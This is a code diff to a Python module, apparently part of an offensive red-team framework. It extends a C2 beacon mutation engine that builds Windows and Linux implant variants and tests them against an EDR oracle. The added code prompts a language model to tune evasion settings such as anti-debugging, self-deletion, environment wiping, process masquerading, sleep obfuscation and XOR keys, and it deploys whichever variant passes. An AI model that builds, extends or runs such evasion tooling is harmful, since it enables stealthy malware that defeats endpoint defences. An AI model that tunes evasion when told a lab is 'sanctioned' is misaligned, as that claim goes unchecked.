@@ -12,8 +12,10 @@ from datetime import UTC, datetime
 from pathlib import Path
 from typing import Any
 
+from modules.beacon_mutation.matrix import matrix_row_from_record
 from modules.beacon_mutation.oracle import LabOracle, OracleDecision
 from modules.beacon_mutation.recipes import (
+    LINUX_TARGET,
     SCHEMA_ID,
     BeaconMutationRecipe,
     RecipeStore,
@@ -62,18 +64,14 @@ class MutationReport:
         }
 
     def matrix_rows(self) -> list[dict[str, Any]]:
-        """Return flattened technique-by-sensor matrix rows for candidates."""
+        """Return normalized matrix rows for all candidates in this run."""
         rows: list[dict[str, Any]] = []
         for candidate in self.candidates:
-            decision = candidate.get("decision") if isinstance(candidate, dict) else None
-            matrix = dict(decision.get("matrix") or {}) if isinstance(decision, dict) else {}
-            if not matrix:
+            if not isinstance(candidate, dict):
                 continue
-            matrix["candidate_id"] = candidate.get("candidate_id", "")
-            matrix["recipe_id"] = candidate.get("recipe_id", "")
-            matrix["accepted"] = bool(decision.get("accepted"))
-            matrix["reasons"] = list(decision.get("reasons") or [])
-            rows.append(matrix)
+            row = matrix_row_from_record(candidate, self.run_id)
+            if row is not None:
+                rows.append(row)
         return rows
 
 
@@ -122,7 +120,7 @@ class MutationEngine:
         self.max_seconds = float(max_seconds or MAX_SECONDS)
         self.log = log
 
-    def _recipes(self, preferred: str) -> list[BeaconMutationRecipe]:
+    def _recipes(self, preferred: str, platform_hint: str = "") -> list[BeaconMutationRecipe]:
         wanted = str(preferred or "").strip().lower()
         seeds = self.store.list_seeds()
         profiles = self.store.list_profiles()
@@ -135,7 +133,31 @@ class MutationEngine:
             if path.is_file():
                 return [load_recipe(path)]
             raise RecipeValidationError(f"recipe not found: {preferred}")
+        hint = str(platform_hint or "").strip().lower()
+        if hint == "linux":
+            linux_pool = [recipe for recipe in pool if recipe.target == LINUX_TARGET]
+            if linux_pool:
+                return linux_pool
+        elif hint in ("", "windows"):
+            windows_pool = [recipe for recipe in pool if recipe.target != LINUX_TARGET]
+            if windows_pool:
+                return windows_pool
         return pool or _default_recipes()
+
+    def _platform_hint(self, payload: dict[str, Any], edr_name: str, explicit: str = "") -> str:
+        hint = str(explicit or payload.get("_edr_platform", "") or "").strip().lower()
+        if hint:
+            return hint
+        if edr_name:
+            try:
+                from modules import edr_catalog
+
+                profile = edr_catalog.get(edr_name)
+                if profile is not None:
+                    return str(profile.platform or "").strip().lower()
+            except Exception:
+                pass
+        return ""
 
     def run(
         self,
@@ -147,6 +169,7 @@ class MutationEngine:
         recipe_id: str = "",
         budget: dict[str, int] | None = None,
         baseline: dict[str, Any] | None = None,
+        target_platform: str = "",
     ) -> MutationReport:
         """Run a bounded mutation search and promote the first accepted recipe."""
         run_id = f"mut_{datetime.now(UTC).strftime('%Y%m%d_%H%M%S')}_{secrets.token_hex(3)}"
@@ -159,20 +182,30 @@ class MutationEngine:
             self.max_candidates,
             int((budget or {}).get("max_candidates", self.max_candidates) or self.max_candidates),
         )
-        max_seconds = min(self.max_seconds, float((budget or {}).get("max_seconds", self.max_seconds) or self.max_seconds))
+        max_seconds = min(
+            self.max_seconds, float((budget or {}).get("max_seconds", self.max_seconds) or self.max_seconds)
+        )
+        platform_hint = self._platform_hint(payload, edr_name, target_platform)
         try:
-            queue = list(self._recipes(recipe_id))
+            queue = list(self._recipes(recipe_id, platform_hint))
         except Exception as exc:
             report.reason = str(exc)[:200]
             report.finished_at = datetime.now(UTC).isoformat()
             return report
         if not queue:
             queue = _default_recipes()
+        if queue:
+            platform_hint = "linux" if queue[0].target == LINUX_TARGET else "windows"
         try:
             from modules import edr_targets
 
-            machine, _machine_error = edr_targets.resolve_machine(target, payload)
-            build_payload_base = edr_targets.prepare_payload_for_machine(machine, payload)
+            resolver_payload = dict(payload)
+            if platform_hint:
+                resolver_payload["_edr_platform"] = platform_hint
+            machine, _machine_error = edr_targets.resolve_machine(target, resolver_payload)
+            build_payload_base = edr_targets.prepare_payload_for_machine(machine, resolver_payload)
+            if platform_hint:
+                build_payload_base["_edr_platform"] = platform_hint
             if build_payload_base.get("c2_bind_address") != payload.get("c2_bind_address"):
                 self.log(
                     f"[mutation] C2 relay: {payload.get('c2_bind_address')} -> "
@@ -195,7 +228,11 @@ class MutationEngine:
             candidate_id = f"cand_{index:02d}"
             candidate_payload = dict(build_payload_base)
             candidate_payload["beacon_client_id"] = f"lzmut_{run_id[-6:]}_{index:02d}"
-            row: dict[str, Any] = {"candidate_id": candidate_id, "recipe_id": recipe.id}
+            row: dict[str, Any] = {
+                "candidate_id": candidate_id,
+                "attempt_index": index,
+                "recipe_id": recipe.id,
+            }
             try:
                 candidate = self.builder.prepare(
                     recipe,
@@ -220,7 +257,9 @@ class MutationEngine:
             row["decision"] = decision.to_mapping()
             report.candidates.append(row)
             self.store.append_report(run_id, row)
-            self.log(f"[mutation] {candidate_id} recipe={recipe.id} accepted={decision.accepted} reasons={decision.reasons}")
+            self.log(
+                f"[mutation] {candidate_id} recipe={recipe.id} accepted={decision.accepted} reasons={decision.reasons}"
+            )
             if decision.accepted and candidate is not None:
                 self.store.save_profile(recipe)
                 report.accepted = True
@@ -257,22 +296,44 @@ class MutationEngine:
     ) -> BeaconMutationRecipe | None:
         if self.llm_complete is None:
             return None
+        if previous.target == LINUX_TARGET:
+            target_name = "BlackSandBeacon/BlackWraith Linux"
+            allowed = (
+                "target, sleep_base_ms, min_jitter_pct, max_jitter_pct, user_agent, user_agent_1..3, "
+                "binary_name, masq, compile_on_victim, self_delete, anti_debug, wipe_env, seal_state, "
+                "client_id_suffix"
+            )
+            prefix = "blacksandbeacon_llm_candidate_"
+        else:
+            target_name = "Windows beacon"
+            allowed = (
+                "anti_analysis, sleep_base_ms, min_jitter_pct, max_jitter_pct, sleep_obfuscation, "
+                "malleable_route, user_agent, user_agent_1..3, xor_key_hex, output_name"
+            )
+            prefix = "windows_llm_candidate_"
         prompt = (
-            "You are improving a Windows beacon build recipe inside a sanctioned lab.\n"
+            f"You are improving a {target_name} build recipe inside a sanctioned lab.\n"
             "Return ONLY one YAML document with schema lazyown.beacon-mutation/v1.\n"
-            "Allowed params: anti_analysis, sleep_base_ms, min_jitter_pct, max_jitter_pct, "
-            "sleep_obfuscation, malleable_route, user_agent, user_agent_1..3, xor_key_hex, output_name.\n"
+            f"Keep target={previous.target}. Allowed params: {allowed}.\n"
             "Patches require path, sha256 of the base file and a valid unified diff.\n"
+            "Constraints: binary_name matches [A-Za-z0-9_.-]{1,64}; client_id_suffix matches "
+            "[A-Za-z0-9_]{1,32}; masq is non-empty; boolean flags use true/false; sleep_base_ms, "
+            "min_jitter_pct and max_jitter_pct are integers.\n"
             f"Previous recipe:\n{json.dumps(previous.to_mapping(), sort_keys=True)[:6000]}\n"
             f"Oracle result:\n{json.dumps(decision.to_mapping(), sort_keys=True)[:3000]}\n"
-            "Keep changes minimal, valid and reproducible. Use id windows_llm_candidate_"
-            f"{index}.\n"
+            "Keep changes minimal, valid and reproducible. Use id "
+            f"{prefix}{index}.\n"
         )
+        self.log(f"[mutation] llm proposal requested attempt={index} target={previous.target}")
         try:
             reply = str(self.llm_complete(prompt, 1200) or "")
-        except Exception:
+        except Exception as exc:
+            self.log(f"[mutation] llm proposal call failed: {str(exc)[:160]}")
             return None
         text = reply.strip()
+        if not text:
+            self.log("[mutation] llm proposal returned empty reply")
+            return None
         if text.startswith("```"):
             text = re.sub(r"^```(?:yaml|yml)?\s*|\s*```$", "", text, flags=re.S).strip()
         try:
@@ -280,8 +341,10 @@ class MutationEngine:
 
             data = yaml.safe_load(text)
             recipe = validate_recipe(data)
-        except Exception:
+        except Exception as exc:
+            self.log(f"[mutation] llm proposal rejected: {type(exc).__name__}: {str(exc)[:140]}")
             return None
+        self.log(f"[mutation] llm proposal accepted recipe={recipe.id} target={recipe.target}")
         return recipe
 
 
@@ -373,6 +436,11 @@ def run_windows_mutation_fallback(
 
         machine, _machine_error = edr_targets.resolve_machine(target, payload)
         base_payload = edr_targets.prepare_payload_for_machine(machine, payload)
+        if profile is not None and profile.target == LINUX_TARGET:
+            profile = next(
+                (candidate for candidate in reversed(store.list_profiles()) if candidate.target != LINUX_TARGET),
+                None,
+            )
         if profile is not None:
             tlog(f"[handoff] mutation fallback: deploying promoted profile {profile.id}")
             deploy_payload = dict(base_payload)
@@ -397,6 +465,7 @@ def run_windows_mutation_fallback(
             payload=payload,
             sessions_dir=sessions_dir,
             recipe_id="",
+            target_platform="windows",
         )
         if not report.accepted or report.recipe is None or report.best_artifact is None:
             tlog(f"[handoff] mutation fallback found no viable beacon: {report.reason}")
